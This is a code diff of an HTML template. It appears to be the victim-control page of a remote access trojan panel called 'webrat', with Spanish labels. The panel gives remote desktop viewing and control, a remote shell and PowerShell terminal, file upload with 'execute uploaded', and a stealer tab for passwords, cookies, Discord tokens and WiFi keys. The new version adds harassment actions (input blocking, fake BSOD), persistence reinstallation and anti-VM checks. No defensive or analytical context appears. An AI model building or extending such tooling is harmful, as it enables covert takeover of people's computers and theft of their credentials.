@@ -1,80 +1,95 @@
 <!doctype html>
-<html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
-<title>webrat - {{ s.hostname }}</title><link rel="stylesheet" href="/static/style.css"></head>
+<html lang="es"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>webrat — {{ s.hostname }}</title><link rel="stylesheet" href="/static/style.css"></head>
 <body data-sid="{{ s.id }}">
-<div class="shell">
-  <aside class="rail">
-    <div class="logo">&#9672;</div><a class="ico" href="/panel">&#8592;</a>
-    <div class="spacer"></div><a class="ico" href="/logout">&#9211;</a>
-  </aside>
-  <main class="content">
-    <header class="topbar">
-      <h1>{{ s.hostname or 'unknown' }} <small>{{ s.username }} &middot; {{ s.os_name }} &middot; {{ s.ip }}</small></h1>
-      <div class="tabs">
-        <button class="tab active" data-tab="rat">RAT</button>
-        <button class="tab" data-tab="stealer">STEALER</button>
-      </div>
-    </header>
+<div class="app">
+  <nav class="rail">
+    <a class="brand" href="/panel">◈</a>
+    <button class="rtab on" data-tab="desk" title="Escritorio">▣</button>
+    <button class="rtab" data-tab="files" title="Archivos">▤</button>
+    <button class="rtab" data-tab="term" title="Terminal">▸</button>
+    <button class="rtab" data-tab="steal" title="Stealer">◆</button>
+    <button class="rtab" data-tab="troll" title="Troll">✦</button>
+    <button class="rtab" data-tab="log" title="Log">≡</button>
+    <div class="grow"></div>
+    <a class="rtab" href="/logout" title="Salir">⏻</a>
+  </nav>
 
-    <section id="tab-rat">
-      <div class="card">
-        <h2>Remote desktop
-          <span>
-            <button id="livebtn" class="mini">stream</button>
-            <button id="ctrlbtn" class="mini">control</button>
-          </span>
-        </h2>
-        <canvas id="screen" width="1280" height="720" tabindex="0"></canvas>
-        <p class="muted">stream = ver pantalla · control = enviar mouse/teclado</p>
+  <header class="bar">
+    <div class="id"><b>{{ s.hostname or 'unknown' }}</b>
+      <span>{{ s.username }} · {{ s.os_name }} · {{ s.ip }}</span></div>
+    <div class="stat"><i id="lat"></i><em id="ws">offline</em></div>
+  </header>
+
+  <main class="body">
+    <section class="pane on" id="p-desk">
+      <div class="deskhead">
+        <button id="live" class="btn">▶ stream</button>
+        <button id="ctrl" class="btn">⌘ control</button>
+        <label class="sld">fps <input type="range" id="fps" min="1" max="20" value="8"><b id="fpsv">8</b></label>
+        <label class="sld">calidad <input type="range" id="q" min="20" max="90" value="55"><b id="qv">55</b></label>
+        <span class="hint">click en el canvas para capturar teclado</span>
       </div>
-      <div class="split">
-        <div class="card">
-          <h2>Terminal</h2>
-          <div id="term" class="term"></div>
-          <form id="termform" class="row">
-            <select id="ttype"><option value="shell">shell</option><option value="powershell">powershell</option></select>
-            <input id="tcmd" placeholder="comando..." autocomplete="off"><button>run</button>
-          </form>
-        </div>
-        <div class="card">
-          <h2>Keylogger <span><button id="kltoggle" class="mini">start</button><button id="klclear" class="mini">clear</button></span></h2>
-          <pre id="keylog" class="out"></pre>
-        </div>
-      </div>
-      <div class="split">
-        <div class="card">
-          <h2>Processes <span><button class="mini" data-task="listproc">refresh</button></span></h2>
-          <form id="killform" class="row"><input id="killpid" placeholder="PID a matar"><button>kill</button></form>
-          <pre id="proc" class="out"></pre>
-        </div>
-        <div class="card">
-          <h2>Files <span><button class="mini" data-task="listdir" data-cmd=".">list .</button></span></h2>
-          <form id="fileform" class="row"><input id="fpath" placeholder="ruta..."><button>list</button></form>
-          <div class="row">
-            <input type="file" id="upfile"><button id="upbtn" type="button">upload</button>
-            <button id="dlbtn" type="button" class="mini">download path</button>
-          </div>
-          <pre id="files" class="out"></pre>
-        </div>
-      </div>
-      <div class="card">
-        <h2>Tools <span>
-          <button class="mini" data-task="clip_get">clipboard</button>
-          <button class="mini" data-task="wins_list">windows</button>
-          <button class="mini" data-task="screenshot">screenshot</button>
-        </span></h2>
-        <pre id="tools" class="out"></pre>
-      </div>
+      <canvas id="scr" width="1600" height="900" tabindex="0"></canvas>
     </section>
 
-    <section id="tab-stealer" class="hidden">
-      <div class="row"><button id="stealbtn" class="mini">run stealer</button><span id="stealstate" class="muted"></span></div>
-      <div class="card"><h2>Passwords</h2><div id="s-pass" class="tablebox"></div></div>
-      <div class="card"><h2>Cookies</h2><div id="s-cookie" class="tablebox"></div></div>
-      <div class="card"><h2>Tokens / Discord</h2><div id="s-token" class="tablebox"></div></div>
-      <div class="card"><h2>WiFi</h2><div id="s-wifi" class="tablebox"></div></div>
-      <div class="card"><h2>System</h2><div id="s-system" class="tablebox"></div></div>
+    <section class="pane" id="p-files">
+      <div class="row">
+        <input id="cwd" class="in" placeholder="C:\Users\..." value=".">
+        <button class="btn" id="go">ir</button>
+        <button class="btn" id="up">↑</button>
+        <button class="btn" id="mkdir">+ dir</button>
+      </div>
+      <div class="row">
+        <input id="upath" class="in" placeholder="ruta destino (vacío = cwd)">
+        <input type="file" id="ufile" multiple hidden>
+        <button class="btn" id="pick">subir</button>
+        <button class="btn acc" id="runlast">ejecutar subido</button>
+      </div>
+      <div id="flist" class="flist"></div>
+      <div class="row"><button class="btn" id="pulls">descargas</button></div>
+      <div id="pullsbox" class="flist"></div>
     </section>
+
+    <section class="pane" id="p-term">
+      <div id="term" class="term"></div>
+      <form id="tform" class="row">
+        <select id="tsel" class="in sel"><option value="shell">shell</option><option value="powershell">powershell</option></select>
+        <input id="tcmd" class="in" placeholder="comando…" autocomplete="off">
+        <button class="btn acc">run</button>
+      </form>
+    </section>
+
+    <section class="pane" id="p-steal">
+      <div class="row"><button class="btn acc" id="stealrun">ejecutar stealer</button><span id="sstate" class="hint"></span></div>
+      <div id="sout"></div>
+    </section>
+
+    <section class="pane" id="p-troll">
+      <div class="troll">
+        <button class="tb" data-a="flip">girar pantalla</button>
+        <button class="tb" data-a="invert">invertir color</button>
+        <button class="tb" data-a="block_input">bloquear input</button>
+        <button class="tb" data-a="block_input" data-on="0">liberar input</button>
+        <button class="tb" data-a="swap_mouse">invertir mouse</button>
+        <button class="tb" data-a="swap_mouse" data-on="0">mouse normal</button>
+        <button class="tb" data-a="mute">mutear</button>
+        <button class="tb" data-a="volume" data-up="1">vol +</button>
+        <button class="tb" data-a="volume" data-up="0">vol −</button>
+        <button class="tb" data-a="taskbar">ocultar barra</button>
+        <button class="tb" data-a="lock">bloquear sesión</button>
+        <button class="tb" data-a="beep">beeps</button>
+        <button class="tb" data-a="bsod">BSOD fake</button>
+        <button class="tb" data-a="cd_tray">abrir bandeja CD</button>
+      </div>
+      <div class="row"><input id="turl" class="in" placeholder="https://…"><button class="btn" data-a="open_url">abrir URL</button></div>
+      <div class="row"><input id="tmsg" class="in" placeholder="texto del msgbox"><button class="btn" data-a="msgbox">msgbox</button></div>
+      <div class="row"><input id="twall" class="in" placeholder="ruta .jpg wallpaper"><button class="btn" data-a="wallpaper">wallpaper</button></div>
+      <div class="row"><button class="btn" data-task="persist">reinstalar persistencia</button><button class="btn" data-task="anti_vm">probar anti-VM</button></div>
+      <pre id="tout" class="out"></pre>
+    </section>
+
+    <section class="pane" id="p-log"><div id="log" class="log"></div></section>
   </main>
 </div>
 <script src="/static/app.js"></script>
